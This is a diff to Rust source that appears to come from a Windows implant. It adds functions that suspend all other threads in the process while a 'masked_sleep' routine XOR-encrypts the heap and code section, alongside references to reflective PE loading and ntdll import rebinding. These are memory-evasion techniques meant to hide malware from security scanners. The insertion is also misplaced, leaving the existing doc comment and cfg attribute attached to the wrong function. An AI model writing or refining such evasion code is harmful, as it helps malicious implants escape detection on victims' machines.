@@ -82,6 +82,8 @@ pub fn masked_sleep(duration: std::time::Duration, key: &mut [u8; 32]) {
     for b in key.iter_mut() { *b ^= mask; }
 
     #[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
+    let frozen = freeze_threads();
+    #[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
     xor_heap(mask);
 
     // Step 5: XOR-encrypt .text during sleep if bounds were stored by reflect_pe.
@@ -94,6 +96,8 @@ pub fn masked_sleep(duration: std::time::Duration, key: &mut [u8; 32]) {
 
     #[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
     xor_heap(mask);
+    #[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
+    thaw_threads(frozen);
 
     for b in key.iter_mut() { *b ^= mask; }
 }
@@ -593,6 +597,57 @@ unsafe fn rebind_ntdll_iat() {
 /// Called twice (before and after sleep) to encrypt and then decrypt in place.
 /// HeapLock prevents concurrent allocations from racing with our walk.
 #[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
+/// Suspend every thread in this process except the caller.
+/// Returns handles that must be passed to thaw_threads.
+#[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
+fn freeze_threads() -> Vec<isize> {
+    use windows_sys::Win32::Foundation::CloseHandle;
+    use windows_sys::Win32::System::Diagnostics::ToolHelp::{
+        CreateToolhelp32Snapshot, Thread32First, Thread32Next, THREADENTRY32, TH32CS_SNAPTHREAD,
+    };
+    use windows_sys::Win32::System::Threading::{
+        GetCurrentProcessId, GetCurrentThreadId, OpenThread, SuspendThread,
+    };
+    const THREAD_SUSPEND_RESUME: u32 = 0x0002;
+    const INVALID_HANDLE_VALUE: isize = -1isize;
+
+    let mut handles: Vec<isize> = Vec::new();
+    let cur_pid = unsafe { GetCurrentProcessId() };
+    let cur_tid = unsafe { GetCurrentThreadId() };
+
+    let snap = unsafe { CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0) };
+    if snap == INVALID_HANDLE_VALUE || snap == 0 { return handles; }
+
+    let mut entry: THREADENTRY32 = unsafe { core::mem::zeroed() };
+    entry.dwSize = core::mem::size_of::<THREADENTRY32>() as u32;
+
+    if unsafe { Thread32First(snap, &mut entry) } != 0 {
+        loop {
+            if entry.th32OwnerProcessID == cur_pid && entry.th32ThreadID != cur_tid {
+                let h = unsafe { OpenThread(THREAD_SUSPEND_RESUME, 0, entry.th32ThreadID) };
+                if h != 0 && h != INVALID_HANDLE_VALUE {
+                    unsafe { SuspendThread(h); }
+                    handles.push(h);
+                }
+            }
+            entry.dwSize = core::mem::size_of::<THREADENTRY32>() as u32;
+            if unsafe { Thread32Next(snap, &mut entry) } == 0 { break; }
+        }
+    }
+    unsafe { CloseHandle(snap); }
+    handles
+}
+
+/// Resume and close handles returned by freeze_threads.
+#[cfg(all(target_os = "windows", feature = "heap-encrypt"))]
+fn thaw_threads(handles: Vec<isize>) {
+    use windows_sys::Win32::Foundation::CloseHandle;
+    use windows_sys::Win32::System::Threading::ResumeThread;
+    for h in handles {
+        unsafe { ResumeThread(h); CloseHandle(h); }
+    }
+}
+
 fn xor_heap(key: u8) {
     use windows_sys::Win32::System::Memory::{
         GetProcessHeap, HeapLock, HeapUnlock, HeapWalk, PROCESS_HEAP_ENTRY,
@@ -606,7 +661,6 @@ fn xor_heap(key: u8) {
         if HeapLock(heap) == 0 { return; }
 
         let mut entry: PROCESS_HEAP_ENTRY = core::mem::zeroed();
-        // HeapWalk returns 0 when there are no more entries.
         while HeapWalk(heap, &mut entry) != 0 {
             if entry.wFlags & PROCESS_HEAP_ENTRY_BUSY != 0 {
                 let ptr = entry.lpData as *mut u8;
